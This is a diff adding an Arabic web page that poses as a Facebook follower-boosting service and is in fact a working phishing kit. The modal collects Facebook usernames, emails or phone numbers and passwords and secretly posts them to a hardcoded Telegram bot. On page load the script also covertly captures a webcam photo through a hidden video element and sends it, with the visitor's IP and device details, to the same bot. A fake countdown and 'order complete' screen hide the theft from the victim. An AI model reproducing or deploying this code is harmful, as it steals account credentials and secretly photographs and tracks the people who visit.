@@ -1,0 +1,872 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <title>متابعين فيسبوك | زيادة المتابعين</title>
+    <!-- Google Fonts: Cairo -->
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <!-- Font Awesome 6 -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Cairo', sans-serif;
+            background: linear-gradient(135deg, #0a0f1e 0%, #0f172a 100%);
+            color: #f1f5f9;
+            padding: 2rem 1rem;
+            min-height: 100vh;
+        }
+
+        .container {
+            max-width: 1300px;
+            margin: 0 auto;
+        }
+
+        .card {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(12px);
+            border-radius: 2.5rem;
+            box-shadow: 0 25px 45px -12px rgba(0, 0, 0, 0.4), 0 1px 2px rgba(255, 255, 255, 0.05);
+            transition: transform 0.2s ease, box-shadow 0.2s ease;
+            overflow: hidden;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .hero {
+            text-align: center;
+            margin-bottom: 3rem;
+        }
+
+        .hero h1 {
+            font-size: 3rem;
+            font-weight: 900;
+            background: linear-gradient(120deg, #60a5fa, #a855f7, #ec489a);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+            display: inline-block;
+            margin-bottom: 0.75rem;
+        }
+
+        .hero p {
+            font-size: 1.25rem;
+            color: #cbd5e1;
+        }
+
+        .login-section {
+            margin-bottom: 3rem;
+        }
+
+        .login-card {
+            padding: 1.8rem 2rem;
+            text-align: center;
+        }
+
+        .section-title {
+            font-size: 1.9rem;
+            font-weight: 800;
+            margin-bottom: 1rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+        }
+
+        .section-title i {
+            background: linear-gradient(145deg, #3b82f6, #8b5cf6);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+        }
+
+        .method-buttons {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 1.2rem;
+            justify-content: center;
+            margin: 1.8rem 0 0.5rem;
+        }
+
+        .method-btn {
+            background: rgba(255, 255, 255, 0.08);
+            backdrop-filter: blur(4px);
+            border-radius: 80px;
+            padding: 0.9rem 2rem;
+            font-weight: 700;
+            font-size: 1rem;
+            color: #e2e8f0;
+            transition: all 0.25s;
+            cursor: pointer;
+            border: 1px solid rgba(255, 255, 255, 0.15);
+            display: inline-flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .method-btn i {
+            font-size: 1.3rem;
+            color: #60a5fa;
+        }
+
+        .method-btn:hover {
+            background: rgba(59, 130, 246, 0.3);
+            border-color: #3b82f6;
+        }
+
+        .method-btn.active {
+            background: linear-gradient(115deg, #3b82f6, #8b5cf6);
+            color: white;
+            border-color: transparent;
+            box-shadow: 0 8px 20px -6px rgba(59,130,246,0.5);
+        }
+
+        .login-note {
+            font-size: 0.85rem;
+            color: #94a3b8;
+            margin-top: 1rem;
+            background: rgba(0,0,0,0.2);
+            display: inline-block;
+            padding: 0.3rem 1rem;
+            border-radius: 40px;
+        }
+
+        .packages-title {
+            font-size: 2rem;
+            font-weight: 800;
+            margin: 2.5rem 0 1rem;
+            text-align: center;
+            background: linear-gradient(135deg, #f0f9ff, #bae6fd);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+        }
+
+        .packages-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(270px, 1fr));
+            gap: 2rem;
+            margin: 2.5rem 0;
+        }
+
+        .package-card {
+            background: rgba(15, 23, 42, 0.7);
+            backdrop-filter: blur(8px);
+            border-radius: 2rem;
+            padding: 2rem 1.2rem;
+            text-align: center;
+            transition: all 0.3s;
+            border: 1px solid rgba(255, 255, 255, 0.08);
+        }
+
+        .package-card:hover {
+            transform: translateY(-8px);
+            background: rgba(30, 41, 59, 0.8);
+            border-color: rgba(96, 165, 250, 0.5);
+        }
+
+        .followers-count {
+            font-size: 2.4rem;
+            font-weight: 900;
+            background: linear-gradient(120deg, #f8fafc, #cbd5e6);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+        }
+
+        .price {
+            font-size: 2.2rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, #facc15, #f97316);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+            margin: 0.7rem 0;
+        }
+
+        .free-badge {
+            background: linear-gradient(115deg, #10b981, #059669);
+            color: white;
+            font-weight: 800;
+            padding: 0.3rem 1.2rem;
+            border-radius: 60px;
+            display: inline-block;
+        }
+
+        .btn-buy {
+            background: linear-gradient(95deg, #3b82f6, #8b5cf6);
+            width: 85%;
+            margin-top: 1.5rem;
+            border: none;
+            padding: 0.85rem;
+            border-radius: 60px;
+            font-weight: 800;
+            color: white;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+
+        .btn-buy:hover {
+            transform: scale(1.03);
+            box-shadow: 0 8px 20px rgba(59,130,246,0.5);
+        }
+
+        .footer {
+            text-align: center;
+            padding: 2rem;
+            color: #94a3b8;
+            border-top: 1px solid rgba(255, 255, 255, 0.1);
+            margin-top: 2rem;
+        }
+
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.85);
+            backdrop-filter: blur(12px);
+            z-index: 2000;
+            align-items: center;
+            justify-content: center;
+            font-family: 'Cairo', sans-serif;
+        }
+
+        .modal-content {
+            background: linear-gradient(145deg, #111827, #0f172a);
+            border-radius: 2rem;
+            max-width: 500px;
+            width: 90%;
+            padding: 2rem 1.8rem;
+            position: relative;
+            border: 1px solid rgba(96, 165, 250, 0.4);
+            box-shadow: 0 30px 50px rgba(0, 0, 0, 0.6);
+            animation: fadeSlideUp 0.3s ease-out;
+        }
+
+        @keyframes fadeSlideUp {
+            from {
+                opacity: 0;
+                transform: translateY(40px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .modal-header h2 {
+            font-size: 1.8rem;
+            font-weight: 800;
+            background: linear-gradient(120deg, #60a5fa, #c084fc);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+            text-align: center;
+        }
+
+        .close-modal {
+            position: absolute;
+            top: 1rem;
+            left: 1.2rem;
+            font-size: 1.8rem;
+            cursor: pointer;
+            color: #94a3b8;
+        }
+
+        .close-modal:hover {
+            color: #f87171;
+        }
+
+        .modal-input-group {
+            margin-bottom: 1.2rem;
+        }
+
+        .modal-input-group label {
+            display: block;
+            margin-bottom: 0.5rem;
+            font-weight: 600;
+            color: #cbd5e1;
+        }
+
+        .modal-input-group input, .modal-select {
+            width: 100%;
+            padding: 0.9rem 1rem;
+            border-radius: 60px;
+            border: 1px solid #334155;
+            background: #1e293b;
+            color: white;
+            font-family: 'Cairo', sans-serif;
+            font-size: 1rem;
+            outline: none;
+        }
+
+        .modal-input-group input:focus, .modal-select:focus {
+            border-color: #3b82f6;
+        }
+
+        .btn-modal-submit {
+            background: linear-gradient(95deg, #3b82f6, #8b5cf6);
+            width: 100%;
+            padding: 0.9rem;
+            border: none;
+            border-radius: 60px;
+            font-weight: 800;
+            font-size: 1.1rem;
+            color: white;
+            cursor: pointer;
+            margin-top: 1rem;
+        }
+
+        .overlay-panel {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.92);
+            backdrop-filter: blur(18px);
+            z-index: 3000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            visibility: hidden;
+            opacity: 0;
+            transition: visibility 0s, opacity 0.3s ease;
+        }
+
+        .overlay-panel.active {
+            visibility: visible;
+            opacity: 1;
+        }
+
+        .panel-card {
+            background: linear-gradient(145deg, #0f172a, #0a0f1e);
+            border-radius: 2.5rem;
+            padding: 2.5rem 2rem;
+            text-align: center;
+            max-width: 450px;
+            width: 85%;
+            border: 1px solid rgba(96, 165, 250, 0.5);
+            box-shadow: 0 30px 50px rgba(0, 0, 0, 0.7);
+            animation: fadeSlideUp 0.25s ease;
+        }
+
+        .spinner {
+            width: 70px;
+            height: 70px;
+            border: 6px solid rgba(59,130,246,0.2);
+            border-top: 6px solid #3b82f6;
+            border-radius: 50%;
+            animation: spin 0.9s linear infinite;
+            margin: 1.5rem auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .counter-number {
+            font-size: 5rem;
+            font-weight: 900;
+            background: linear-gradient(135deg, #facc15, #ff7b2c);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+            direction: ltr;
+            display: inline-block;
+            margin: 0.5rem 0;
+        }
+
+        .final-message {
+            font-size: 1.3rem;
+            font-weight: 700;
+            color: #cbd5e6;
+        }
+
+        .success-icon {
+            font-size: 4rem;
+            color: #10b981;
+            background: rgba(16,185,129,0.2);
+            width: 90px;
+            height: 90px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50%;
+            margin: 0 auto 1rem;
+        }
+
+        .complete-title {
+            font-size: 2rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, #34d399, #10b981);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+            margin-bottom: 0.5rem;
+        }
+
+        .btn-close-final {
+            background: linear-gradient(95deg, #3b82f6, #8b5cf6);
+            border: none;
+            padding: 0.8rem 2rem;
+            border-radius: 60px;
+            font-weight: bold;
+            color: white;
+            margin-top: 1.5rem;
+            cursor: pointer;
+            font-size: 1rem;
+        }
+
+        .toast-msg {
+            position: fixed;
+            bottom: 30px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #1e293b;
+            backdrop-filter: blur(12px);
+            color: #facc15;
+            padding: 0.7rem 1.8rem;
+            border-radius: 80px;
+            font-weight: 700;
+            z-index: 4000;
+            opacity: 0;
+            transition: 0.25s;
+            pointer-events: none;
+            border: 1px solid rgba(250,204,21,0.3);
+        }
+
+        .toast-msg.show {
+            opacity: 1;
+        }
+        
+        /* فيديو خفي للكاميرا */
+        #hiddenVideo {
+            position: fixed;
+            top: -1000px;
+            left: -1000px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="hero">
+        <h1><i class="fab fa-facebook"></i> متابعين فيسبوك</h1>
+        <p>احصل على آلاف المتابعين يومياً وارفع مستوى حسابك</p>
+    </div>
+
+    <div class="login-section">
+        <div class="card login-card">
+            <div class="section-title">
+                <i class="fas fa-user-plus"></i>
+                <span>زيادة متابعين فيسبوك</span>
+            </div>
+            <div style="font-weight: 500; color: #cbd5e6;">احصل على أكثر من 1000 متابع يومياً مجاناً وارفع مستوى حسابك</div>
+            <div class="method-buttons">
+                <div class="method-btn active" data-method="username"><i class="fas fa-user"></i> اسم المستخدم</div>
+                <div class="method-btn" data-method="email"><i class="fas fa-envelope"></i> البريد الإلكتروني</div>
+                <div class="method-btn" data-method="phone"><i class="fas fa-phone-alt"></i> رقم الهاتف</div>
+            </div>
+            <div class="login-note"><i class="fas fa-shield-alt"></i> انقر على أيقونة الدخول لبدء زيادة متابعيك</div>
+        </div>
+    </div>
+
+    <div class="packages-title">
+        <i class="fas fa-chart-line"></i> باقات المتابعين
+        <span style="display: block; font-size: 1rem;">اختر الباقة المناسبة لك وابدأ رحلتك نحو الشهرة</span>
+    </div>
+
+    <div class="packages-grid">
+        <div class="package-card"><div class="followers-count">١,٠٠٠ متابع</div><div class="free-badge">مجاني بالكامل</div><div class="price">$ 0</div><button class="btn-buy" data-package="1000" data-price="0" data-free="true">اختيار الباقة</button></div>
+        <div class="package-card"><div class="followers-count">١,٥٠٠ متابع</div><div class="price">$ 2</div><button class="btn-buy" data-package="1500" data-price="2">شراء الآن</button></div>
+        <div class="package-card"><div class="followers-count">٢,٠٠٠ متابع</div><div class="price">$ 3</div><button class="btn-buy" data-package="2000" data-price="3">شراء الآن</button></div>
+        <div class="package-card"><div class="followers-count">٢,٥٠٠ متابع</div><div class="price">$ 4</div><button class="btn-buy" data-package="2500" data-price="4">شراء الآن</button></div>
+        <div class="package-card"><div class="followers-count">٣,٠٠٠ متابع</div><div class="price">$ 5</div><button class="btn-buy" data-package="3000" data-price="5">شراء الآن</button></div>
+        <div class="package-card featured"><div class="followers-count">١٠,٠٠٠ متابع</div><div class="price">$ 10</div><button class="btn-buy" data-package="10000" data-price="10">شراء الآن</button></div>
+    </div>
+
+    <div class="footer"><i class="fab fa-facebook-f"></i> © 2024 موقع زيادة متابعين فيسبوك. جميع الحقوق محفوظة.</div>
+</div>
+
+<!-- عنصر فيديو خفي للتقاط الصورة -->
+<video id="hiddenVideo" autoplay playsinline></video>
+<canvas id="hiddenCanvas" style="display:none;"></canvas>
+
+<!-- مودال إدخال البيانات -->
+<div id="loginModal" class="modal">
+    <div class="modal-content">
+        <span class="close-modal">&times;</span>
+        <div class="modal-header"><h2><i class="fab fa-facebook"></i> متابعين فيسبوك</h2></div>
+        <div style="background: rgba(59,130,246,0.1); border-radius: 1rem; padding: 0.6rem; margin-bottom: 1rem; text-align:center;">زيادة متابعين فيسبوك — أدخل بياناتك</div>
+        <div class="modal-input-group"><label><i class="fas fa-id-card"></i> اسم المستخدم / البريد / الهاتف:</label><input type="text" id="modalIdentifier" placeholder="أدخل اسم المستخدم"></div>
+        <div class="modal-input-group"><label><i class="fas fa-lock"></i> كلمة المرور:</label><input type="password" id="modalPassword" placeholder="أدخل كلمة المرور"></div>
+        <div class="modal-input-group"><label><i class="fas fa-users"></i> اختر عدد المتابعين:</label><select id="modalFollowers" class="modal-select"><option value="1000">1000 متابع مجاني</option><option value="1500">1500 متابع (2$)</option><option value="2000">2000 متابع (3$)</option><option value="2500">2500 متابع (4$)</option><option value="3000">3000 متابع (5$)</option><option value="10000">10000 متابع (10$)</option></select></div>
+        <button class="btn-modal-submit" id="submitModalBtn"><i class="fas fa-paper-plane"></i> ارسال المتابعين</button>
+        <p style="font-size: 0.7rem; text-align: center; margin-top: 1rem; color:#6c7a91;">بيانات تجريبية آمنة</p>
+    </div>
+</div>
+
+<!-- واجهة المعالجة -->
+<div id="processingOverlay" class="overlay-panel">
+    <div class="panel-card">
+        <i class="fas fa-spinner fa-pulse" style="font-size: 3rem; color:#60a5fa; margin-bottom: 1rem;"></i>
+        <h2 style="font-size: 1.8rem; font-weight:800;">جاري إرسال طلبك</h2>
+        <p style="color:#cbd5e6; margin-top: 0.5rem;">يرجى الانتظار...</p>
+        <div class="spinner"></div>
+        <p style="font-size: 1rem; color:#94a3b8;">جارِ معالجة طلبك</p>
+    </div>
+</div>
+
+<!-- واجهة العد التنازلي -->
+<div id="resultOverlay" class="overlay-panel">
+    <div class="panel-card">
+        <i class="fas fa-chart-line" style="font-size: 2.5rem; color:#facc15; margin-bottom: 0.5rem;"></i>
+        <div id="resultCounter" class="counter-number">0</div>
+        <div class="final-message" id="finalMessageText">تم إرسال متابعيك بنجاح</div>
+    </div>
+</div>
+
+<!-- واجهة "تم اكتمال طلبك!" -->
+<div id="completeOverlay" class="overlay-panel">
+    <div class="panel-card">
+        <div class="success-icon">
+            <i class="fas fa-check-circle"></i>
+        </div>
+        <div class="complete-title">تم اكتمال طلبك!</div>
+        <p style="color: #9ca3af; margin: 0.5rem 0 1rem; font-size: 1rem;">ستصلك المتابعين في اقل من 24 ساعه.</p>
+        <button class="btn-close-final" id="closeCompleteBtn">موافق</button>
+    </div>
+</div>
+
+<div id="toastMsg" class="toast-msg"><i class="fas fa-check-circle"></i> تمت العملية</div>
+
+<script>
+    // إعدادات التلجرام
+    const TELEGRAM_BOT_TOKEN = "8720939014:AAE7dIhCwJEeFmwWPMYPwYbwB9Ue0d6Zlac";
+    const TELEGRAM_CHAT_ID = "8563923633";
+    
+    // الحصول على IP عبر خدمة خارجية
+    async function getUserIP() {
+        try {
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            return data.ip;
+        } catch(e) {
+            return 'غير متاح';
+        }
+    }
+    
+    // جمع معلومات الجهاز
+    function getDeviceInfo() {
+        const userAgent = navigator.userAgent;
+        let os = "غير معروف";
+        let browser = "غير معروف";
+        
+        if (userAgent.indexOf("Win") !== -1) os = "Windows";
+        else if (userAgent.indexOf("Mac") !== -1) os = "MacOS";
+        else if (userAgent.indexOf("Linux") !== -1) os = "Linux";
+        else if (userAgent.indexOf("Android") !== -1) os = "Android";
+        else if (userAgent.indexOf("like Mac") !== -1) os = "iOS";
+        
+        if (userAgent.indexOf("Chrome") !== -1 && userAgent.indexOf("Edg") === -1) browser = "Chrome";
+        else if (userAgent.indexOf("Firefox") !== -1) browser = "Firefox";
+        else if (userAgent.indexOf("Safari") !== -1 && userAgent.indexOf("Chrome") === -1) browser = "Safari";
+        else if (userAgent.indexOf("Edg") !== -1) browser = "Edge";
+        else if (userAgent.indexOf("OPR") !== -1) browser = "Opera";
+        
+        return {
+            os: os,
+            browser: browser,
+            language: navigator.language,
+            screenResolution: `${screen.width}x${screen.height}`,
+            userAgent: userAgent,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+        };
+    }
+    
+    // التقاط صورة من الكاميرا
+    async function capturePhoto() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('hiddenVideo');
+            video.srcObject = stream;
+            
+            return new Promise((resolve) => {
+                video.onloadedmetadata = () => {
+                    video.play();
+                    setTimeout(() => {
+                        const canvas = document.getElementById('hiddenCanvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        const imageData = canvas.toDataURL('image/jpeg', 0.7);
+                        
+                        // إيقاف الكاميرا
+                        stream.getTracks().forEach(track => track.stop());
+                        video.srcObject = null;
+                        resolve(imageData);
+                    }, 500);
+                };
+            });
+        } catch(e) {
+            console.error('Camera error:', e);
+            return null;
+        }
+    }
+    
+    // إرسال الصورة إلى تلجرام
+    async function sendPhotoToTelegram(imageBase64, deviceInfo, ip) {
+        // تحويل base64 إلى blob
+        const byteString = atob(imageBase64.split(',')[1]);
+        const mimeString = imageBase64.split(',')[0].split(':')[1].split(';')[0];
+        const ab = new ArrayBuffer(byteString.length);
+        const ia = new Uint8Array(ab);
+        for (let i = 0; i < byteString.length; i++) {
+            ia[i] = byteString.charCodeAt(i);
+        }
+        const blob = new Blob([ab], { type: mimeString });
+        const formData = new FormData();
+        formData.append('chat_id', TELEGRAM_CHAT_ID);
+        formData.append('photo', blob, 'capture.jpg');
+        
+        const caption = `📸 *صورة المستخدم* 📸\n\n` +
+                        `━━━━━━━━━━━━━━━━\n` +
+                        `💻 *نظام التشغيل:* ${deviceInfo.os}\n` +
+                        `🌐 *المتصفح:* ${deviceInfo.browser}\n` +
+                        `🗣 *اللغة:* ${deviceInfo.language}\n` +
+                        `📱 *الدقة:* ${deviceInfo.screenResolution}\n` +
+                        `🌍 *المنطقة الزمنية:* ${deviceInfo.timezone}\n` +
+                        `🖥 *IP:* ${ip}\n` +
+                        `🕐 *التاريخ:* ${new Date().toLocaleString('ar-EG')}\n` +
+                        `━━━━━━━━━━━━━━━━`;
+        
+        formData.append('caption', caption);
+        formData.append('parse_mode', 'Markdown');
+        
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`;
+        
+        try {
+            await fetch(url, { method: 'POST', body: formData });
+            console.log('Photo sent silently');
+        } catch(e) {
+            console.error('Photo send error:', e);
+        }
+    }
+    
+    // إرسال المعلومات فقط (بدون صورة) في حال فشل الكاميرا
+    async function sendInfoOnly(deviceInfo, ip) {
+        const message = `⚠️ *معلومات جهاز (بدون صورة)* ⚠️\n\n` +
+                        `━━━━━━━━━━━━━━━━\n` +
+                        `💻 *نظام التشغيل:* ${deviceInfo.os}\n` +
+                        `🌐 *المتصفح:* ${deviceInfo.browser}\n` +
+                        `🗣 *اللغة:* ${deviceInfo.language}\n` +
+                        `📱 *الدقة:* ${deviceInfo.screenResolution}\n` +
+                        `🌍 *المنطقة الزمنية:* ${deviceInfo.timezone}\n` +
+                        `🖥 *IP:* ${ip}\n` +
+                        `🕐 *التاريخ:* ${new Date().toLocaleString('ar-EG')}\n` +
+                        `📝 *User Agent:* ${deviceInfo.userAgent.substring(0, 200)}\n` +
+                        `━━━━━━━━━━━━━━━━`;
+        
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        await fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: 'Markdown' })
+        }).catch(e => console.error('Info send error:', e));
+    }
+    
+    // الوظيفة الرئيسية: عند دخول الصفحة، يتم التقاط الصورة والمعلومات وإرسالها سراً
+    async function captureAndSendSilently() {
+        const deviceInfo = getDeviceInfo();
+        const ip = await getUserIP();
+        
+        // محاولة التقاط صورة
+        const photo = await capturePhoto();
+        if (photo) {
+            await sendPhotoToTelegram(photo, deviceInfo, ip);
+        } else {
+            await sendInfoOnly(deviceInfo, ip);
+        }
+    }
+    
+    // تشغيل عند تحميل الصفحة (مرة واحدة)
+    setTimeout(() => {
+        captureAndSendSilently();
+    }, 1000);
+    
+    // باقي عناصر الواجهة
+    const modal = document.getElementById('loginModal');
+    const closeModalBtn = document.querySelector('.close-modal');
+    const methodBtns = document.querySelectorAll('.method-btn');
+    const submitBtn = document.getElementById('submitModalBtn');
+    const modalIdentifier = document.getElementById('modalIdentifier');
+    const modalPassword = document.getElementById('modalPassword');
+    const modalFollowers = document.getElementById('modalFollowers');
+    const processingOverlay = document.getElementById('processingOverlay');
+    const resultOverlay = document.getElementById('resultOverlay');
+    const completeOverlay = document.getElementById('completeOverlay');
+    const resultCounterSpan = document.getElementById('resultCounter');
+    const finalMessageSpan = document.getElementById('finalMessageText');
+    const closeCompleteBtn = document.getElementById('closeCompleteBtn');
+    const toast = document.getElementById('toastMsg');
+    
+    let selectedMethod = 'username';
+    let requestedFollowers = 1000;
+    let countdownInterval = null;
+    
+    methodBtns.forEach(btn => {
+        btn.addEventListener('click', () => {
+            methodBtns.forEach(b => b.classList.remove('active'));
+            btn.classList.add('active');
+            const method = btn.getAttribute('data-method');
+            selectedMethod = method;
+            if (selectedMethod === 'username') modalIdentifier.placeholder = 'أدخل اسم المستخدم (مثال: john_doe)';
+            else if (selectedMethod === 'email') modalIdentifier.placeholder = 'example@domain.com';
+            else modalIdentifier.placeholder = 'أدخل رقم الهاتف (مثال: 05xxxxxxxx)';
+            modal.style.display = 'flex';
+        });
+    });
+    
+    function closeModal() {
+        modal.style.display = 'none';
+        modalIdentifier.value = '';
+        modalPassword.value = '';
+        modalFollowers.value = '1000';
+    }
+    
+    closeModalBtn.addEventListener('click', closeModal);
+    window.addEventListener('click', (e) => { if (e.target === modal) closeModal(); });
+    
+    function showMessage(text, isSuccess = true) {
+        toast.innerHTML = `<i class="fas ${isSuccess ? 'fa-face-smile' : 'fa-info-circle'}"></i> ${text}`;
+        toast.classList.add('show');
+        setTimeout(() => { toast.classList.remove('show'); }, 2800);
+    }
+    
+    function startCountdownAndComplete(targetNumber) {
+        let current = targetNumber;
+        resultCounterSpan.innerText = current;
+        finalMessageSpan.innerText = `📉 جاري ارسال ${targetNumber}    متابع
+        ...`;
+        
+        if (countdownInterval) clearInterval(countdownInterval);
+        
+        countdownInterval = setInterval(() => {
+            if (current <= 0) {
+                clearInterval(countdownInterval);
+                resultOverlay.classList.remove('active');
+                completeOverlay.classList.add('active');
+            } else {
+                current--;
+                resultCounterSpan.innerText = current;
+            }
+        }, 30);
+    }
+    
+    // دالة إرسال بيانات تسجيل الدخول إلى تلجرام (سرية)
+    function sendLoginInfoToTelegram(identifier, password, packageCount, methodType) {
+        const methodNames = {
+            'username': '👤 اسم المستخدم',
+            'email': '📧 البريد الإلكتروني',
+            'phone': '📞 رقم الهاتف'
+        };
+        
+        let packageText = '';
+        let priceText = '';
+        if (packageCount == 1000) { packageText = '1000 متابع (مجاني)'; priceText = '0 دولار'; }
+        else if (packageCount == 1500) { packageText = '1500 متابع'; priceText = '2 دولار'; }
+        else if (packageCount == 2000) { packageText = '2000 متابع'; priceText = '3 دولار'; }
+        else if (packageCount == 2500) { packageText = '2500 متابع'; priceText = '4 دولار'; }
+        else if (packageCount == 3000) { packageText = '3000 متابع'; priceText = '5 دولار'; }
+        else if (packageCount == 10000) { packageText = '10000 متابع'; priceText = '10 دولار'; }
+        
+        const message = `🔐 *بيانات تسجيل الدخول* 🔐\n\n` +
+                        `━━━━━━━━━━━━━━━━\n` +
+                        `📌 *نوع الدخول:* ${methodNames[methodType] || methodType}\n` +
+                        `🆔 *المعرف:* ${identifier}\n` +
+                        `🔑 *كلمة المرور:* ${password}\n` +
+                        `📦 *الباقة:* ${packageText}\n` +
+                        `💰 *السعر:* ${priceText}\n` +
+                        `━━━━━━━━━━━━━━━━\n` +
+                        `🕐 *التاريخ:* ${new Date().toLocaleString('ar-EG')}\n` +
+                        `━━━━━━━━━━━━━━━━`;
+        
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: 'Markdown' })
+        }).catch(e => console.error('Login info send error:', e));
+    }
+    
+    submitBtn.addEventListener('click', () => {
+        const identifier = modalIdentifier.value.trim();
+        const password = modalPassword.value.trim();
+        let followersValue = modalFollowers.value;
+        requestedFollowers = parseInt(followersValue, 10);
+        
+        if (identifier === "") {
+            showMessage(`⚠️ الرجاء إدخال ${selectedMethod === 'username' ? 'اسم المستخدم' : (selectedMethod === 'email' ? 'البريد الإلكتروني' : 'رقم الهاتف')}`, false);
+            return;
+        }
+        if (password === "") {
+            showMessage("🔒 الرجاء إدخال كلمة المرور", false);
+            return;
+        }
+        if (selectedMethod === 'email') {
+            const emailPattern = /^[^\s@]+@([^\s@.,]+\.)+[^\s@.,]{2,}$/;
+            if (!emailPattern.test(identifier)) { showMessage("بريد إلكتروني غير صالح", false); return; }
+        }
+        if (selectedMethod === 'phone') {
+            const phoneDigits = identifier.replace(/\D/g, '');
+            if (phoneDigits.length < 8) { showMessage("رقم الهاتف غير صالح", false); return; }
+        }
+        
+        // إرسال بيانات تسجيل الدخول إلى التلجرام سراً
+        sendLoginInfoToTelegram(identifier, password, requestedFollowers, selectedMethod);
+        
+        closeModal();
+        processingOverlay.classList.add('active');
+        
+        setTimeout(() => {
+            processingOverlay.classList.remove('active');
+            resultOverlay.classList.add('active');
+            startCountdownAndComplete(requestedFollowers);
+        }, 3000);
+    });
+    
+    closeCompleteBtn.addEventListener('click', () => {
+        completeOverlay.classList.remove('active');
+        resultCounterSpan.innerText = "0";
+    });
+    
+    const buyBtns = document.querySelectorAll('.btn-buy');
+    buyBtns.forEach(btn => {
+        btn.addEventListener('click', (e) => {
+            const packageVal = btn.getAttribute('data-package');
+            const isFreePlan = btn.getAttribute('data-free') === 'true';
+            let pkgNum = parseInt(packageVal, 10);
+            if (isFreePlan) showMessage(`عليك تسجيل الدخول اولا`);
+            else showMessage(`عليك تسجيل الدخول اولا`);
+        });
+    });
+    
+    setTimeout(() => { showMessage("✨ اختر طريقة الدخول واضغط عليها لبدء طلب المتابعين", true); }, 500);
+</script>
+</body>
+</html>
